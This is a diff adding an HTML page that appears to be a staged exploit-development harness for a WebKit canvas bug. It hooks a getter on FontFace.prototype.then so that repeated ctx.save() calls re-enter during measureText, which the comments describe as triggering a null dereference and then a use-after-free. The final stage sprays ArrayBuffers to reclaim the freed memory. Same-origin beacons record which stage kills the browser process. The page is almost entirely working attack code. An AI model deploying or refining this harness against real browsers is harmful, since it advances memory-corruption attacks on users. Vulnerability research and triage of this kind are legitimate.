@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p888 — p887 hardened: fetch(keepalive) beacons + phase gating so the
+// LAST beacon of a dying WebProcess names the stage precisely.
+//
+// Upstream test shape split into isolated stages:
+//   P0: plain beacon (fetch keepalive), no canvas, no FontFace
+//   P1: + FontFace construction + document.fonts.add (no measureText)
+//   P2: + canvas 2d ctx + save + lineWidth + font set
+//   P3: + FontFace.prototype.then trap with 2 saves (upstream null-deref)
+//   P4: + measureText — the UAF window (upstream canvas2d-measuretext-null-deref.html)
+//   P5: save x18 variant (upstream canvas2d-measuretext-uaf.html)
+//   P6: save x18 + 768B AB spray reclaim
+// Each stage beacons BEFORE executing its risky step — the earliest absent
+// beacon is the killer.
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){
+  say('['+tag+'] '+d);
+  try{ fetch('/beacon/p888-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(), {keepalive:true}); }catch(e){}
+  try{ new Image().src='/beacon/p888i-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){}
+}
+
+function stage2(){
+  bk('P1', 'FontFace ctor + fonts.add');
+  try{
+    var face = new FontFace('MyTestFam', 'local(Helvetica)');
+    face.loaded;
+    document.fonts.add(face);
+  }catch(e){ bk('P1-ERR', String(e).slice(0,50)); }
+
+  bk('P2', 'canvas + save + lineWidth + font set');
+  var ctx = null;
+  try{
+    ctx = document.createElement('canvas').getContext('2d');
+    ctx.save();
+    ctx.lineWidth = 0.5;
+    ctx.font = '10px MyTestFam';
+  }catch(e){ bk('P2-ERR', String(e).slice(0,50)); }
+
+  bk('P3', 'then-getter trap armed (2 saves, null-deref shape)');
+  try{
+    let reentered = false;
+    Object.defineProperty(FontFace.prototype, 'then', {
+      configurable: true,
+      get() {
+        if (reentered) return undefined;
+        reentered = true;
+        ctx.save();
+        ctx.lineWidth = 1;
+        ctx.save();
+        ctx.lineWidth = 2;
+        reentered = false;
+        return undefined;
+      }
+    });
+  }catch(e){ bk('P3-ERR', String(e).slice(0,50)); }
+
+  bk('P4', 'measureText — upstream null-deref trigger');
+  try{
+    let m = ctx.measureText('a');
+    bk('P4R', 'w=' + m.width);
+  }catch(e){ bk('P4-ERR', String(e).slice(0,60)); }
+
+  bk('P5', 're-arm trap with 18 saves (upstream UAF shape)');
+  try{
+    let reentered2 = false;
+    Object.defineProperty(FontFace.prototype, 'then', {
+      configurable: true,
+      get() {
+        if (reentered2) return undefined;
+        reentered2 = true;
+        for (let i = 0; i < 18; i++){
+          ctx.save();
+          ctx.lineWidth = 1 + i;
+        }
+        reentered2 = false;
+        return undefined;
+      }
+    });
+    let m2 = ctx.measureText('b');
+    bk('P5R', 'w=' + m2.width);
+  }catch(e){ bk('P5-ERR', String(e).slice(0,60)); }
+
+  bk('P6', 'spray variant: 18 saves + 64x 768B AB in the realloc window');
+  try{
+    let reentered3 = false;
+    Object.defineProperty(FontFace.prototype, 'then', {
+      configurable: true,
+      get() {
+        if (reentered3) return undefined;
+        reentered3 = true;
+        for (let i = 0; i < 18; i++){
+          ctx.save();
+          ctx.lineWidth = 1 + i;
+          var ab = new ArrayBuffer(768);
+          new Uint32Array(ab)[0] = 0x41424340 + i;
+        }
+        reentered3 = false;
+        return undefined;
+      }
+    });
+    let m3 = ctx.measureText('c');
+    bk('P6R', 'w=' + m3.width + ' aA=' + m3.actualBoundingBoxAscent);
+  }catch(e){ bk('P6-ERR', String(e).slice(0,60)); }
+
+  bk('DONE', 'all stages survived — measureText paths clean on 14.23');
+}
+
+function main(){
+  bk('P0', 'plain fetch-keepalive beacon — P0 arrived means beacons work at all');
+  setTimeout(stage2, 100);
+}
+main();
+</script>
+</body>
+</html>
